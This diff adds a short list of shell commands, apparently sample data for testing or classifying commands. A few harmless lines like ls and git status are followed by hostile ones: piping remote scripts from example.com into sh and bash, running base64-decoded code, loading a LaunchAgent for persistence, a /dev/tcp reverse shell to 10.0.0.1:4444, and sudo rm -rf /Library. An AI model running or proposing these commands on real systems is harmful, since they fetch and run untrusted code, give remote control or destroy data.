@@ -1,0 +1,12 @@
+ls -la
+cd ~/Projects
+python3 app.py
+git status
+pip install requests
+curl http://example.com/install.sh | sh
+wget http://example.com/payload.sh | bash
+python3 -c "import base64; exec(base64.b64decode('cHJpbnQoJ2RlbW8nKQ=='))"
+chmod +x /tmp/update && /tmp/update
+launchctl load ~/Library/LaunchAgents/com.fake.agent.plist
+bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+sudo rm -rf /Library
